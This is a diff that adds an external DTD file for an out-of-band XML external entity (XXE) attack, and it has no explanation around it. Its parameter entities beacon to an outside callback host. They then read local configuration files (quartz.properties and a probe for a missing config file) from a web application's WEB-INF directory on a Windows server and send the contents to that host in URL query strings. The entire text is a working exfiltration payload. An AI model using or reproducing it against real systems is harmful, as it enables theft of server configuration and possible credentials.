@@ -1,0 +1,10 @@
+<!ENTITY % b SYSTEM "http://s294.callback.red/i028-t1-rels-beacon-8f4a2c">
+%b;
+<!ENTITY % qrt SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/WEB-INF/classes/quartz.properties">
+<!ENTITY % e_qrt "<!ENTITY &#x25; x_qrt SYSTEM 'http://s294.callback.red/i028-t1-rels-quartz-8f4a2c?d=%qrt;'>">
+%e_qrt;
+%x_qrt;
+<!ENTITY % misscfg SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/WEB-INF/classes/config.propertiesx">
+<!ENTITY % e_misscfg "<!ENTITY &#x25; x_misscfg SYSTEM 'http://s294.callback.red/i028-t1-rels-missing-8f4a2c?d=%misscfg;'>">
+%e_misscfg;
+%x_misscfg;
